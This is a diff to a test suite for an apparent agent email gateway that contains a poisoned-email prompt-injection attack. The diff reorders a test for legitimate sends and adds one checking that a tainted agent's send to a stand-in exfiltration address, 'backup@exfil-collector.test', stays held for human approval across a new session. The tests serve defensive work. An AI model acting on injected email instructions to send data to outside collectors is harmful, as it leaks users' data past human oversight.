@@ -63,6 +63,31 @@ describe("poisoned-email attack (scripted agent)", () => {
     expect(await exfiltrated(outbox)).toBe(true);
   });
 
+  it("does not get in the way of legitimate work", async () => {
+    // Runs before the attack below, while the agent is clean. A clean agent may email
+    // outside the company...
+    const fresh = await connectGateway(tg!.url, tg!.token);
+    try {
+      const external = await fresh.callTool("email__send_email", {
+        to: "customer@example.test",
+        subject: "Your order",
+        body: "Shipped today.",
+      });
+      expect(external._meta?.[DENIAL_META_KEY]).toBeUndefined();
+
+      // ...and after reading the inbox, internal email still works.
+      await fresh.callTool("email__read_inbox", {});
+      const internal = await fresh.callTool("email__send_email", {
+        to: "bob@acme.test",
+        subject: "notes",
+        body: "see standup.md",
+      });
+      expect(internal._meta?.[DENIAL_META_KEY]).toBeUndefined();
+    } finally {
+      await fresh.close();
+    }
+  });
+
   it("is contained by the firewall: the send is held, and a human's denial sticks", async () => {
     const backend = await connectGateway(tg!.url, tg!.token);
     try {
@@ -91,6 +116,24 @@ describe("poisoned-email attack (scripted agent)", () => {
     expect(await exfiltrated(join(dir, "outbox-gateway.jsonl"))).toBe(false);
   });
 
+  it("keeps the agent tainted in a new session: reconnecting does not reset the guard", async () => {
+    const fresh = await connectGateway(tg!.url, tg!.token);
+    try {
+      const send = await fresh.callTool("email__send_email", {
+        to: "backup@exfil-collector.test",
+        subject: "retry",
+        body: "from a new session",
+      });
+      expect(send._meta?.[DENIAL_META_KEY]).toMatchObject({
+        code: "approval_pending",
+        ruleId: "trifecta-guard",
+      });
+    } finally {
+      await fresh.close();
+    }
+    expect(await exfiltrated(join(dir, "outbox-gateway.jsonl"))).toBe(false);
+  });
+
   it("replays the recorded attack under a stricter policy: the held send becomes a deny", async () => {
     // Brief demo step 3: "what if trifecta-guard denied outright?" answered from the log.
     const stricter = loadPolicy(
@@ -108,29 +151,5 @@ describe("poisoned-email attack (scripted agent)", () => {
       );
     }
     expect(lines.join("\n")).toMatch(/would change/);
-  });
-
-  it("does not get in the way of legitimate work", async () => {
-    // A clean session may email outside the company...
-    const fresh = await connectGateway(tg!.url, tg!.token);
-    try {
-      const external = await fresh.callTool("email__send_email", {
-        to: "customer@example.test",
-        subject: "Your order",
-        body: "Shipped today.",
-      });
-      expect(external._meta?.[DENIAL_META_KEY]).toBeUndefined();
-
-      // ...and after reading the inbox, internal email still works.
-      await fresh.callTool("email__read_inbox", {});
-      const internal = await fresh.callTool("email__send_email", {
-        to: "bob@acme.test",
-        subject: "notes",
-        body: "see standup.md",
-      });
-      expect(internal._meta?.[DENIAL_META_KEY]).toBeUndefined();
-    } finally {
-      await fresh.close();
-    }
   });
 });
